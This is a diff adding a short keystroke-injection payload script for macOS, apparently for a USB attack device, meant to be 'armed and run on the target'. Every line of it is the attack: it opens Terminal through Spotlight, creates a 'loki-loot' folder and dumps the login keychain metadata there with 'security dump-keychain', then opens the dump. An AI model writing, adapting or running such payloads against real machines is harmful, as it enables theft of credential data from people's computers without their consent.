@@ -1,0 +1,14 @@
+REM TITLE: Dumps the login keychain metadata to ~/Desktop/loki-loot/keychain-dump.txt (click Allow on prompts)
+REM OS: macOS
+REM RISK: medium - copies local data
+REM REQUIRES: macOS Terminal
+REM USAGE: arm + run on the target
+DELAY 600
+GUI SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN mkdir -p ~/Desktop/loki-loot
+STRINGLN security dump-keychain > ~/Desktop/loki-loot/keychain-dump.txt
+STRINGLN open -a TextEdit ~/Desktop/loki-loot/keychain-dump.txt
